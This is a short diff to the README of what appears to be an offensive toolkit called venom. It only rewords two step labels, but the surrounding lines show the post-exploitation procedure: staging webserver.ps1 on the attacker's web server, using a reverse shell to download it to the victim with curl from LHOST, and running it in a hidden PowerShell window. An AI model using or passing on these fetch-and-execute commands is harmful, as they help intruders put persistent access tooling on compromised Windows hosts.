@@ -55,11 +55,11 @@ If executed with administrator privileges then this cmdlet **add's one firewall 
 
         cp venom/aux/webserver.ps1 /var/www/html/webserver.ps1
 
-   2º - Then upload the webserver using the reverse tcp shell (handler prompt)<br />
+   2º - Then upload the webserver using the reverse tcp shell prompt<br />
 
         cmd /c curl http://LHOST/webserver.ps1 -o %tmp%\webserver.ps1
 
-   3º - Now remote execute webserver using the reverse tcp shell (handler prompt)<br />
+   3º - Now remote execute webserver using the reverse tcp shell prompt<br />
 
         powershell -W 1 -File "$Env:TMP\webserver.ps1" -SForce 3 -SEnum Verbose
 
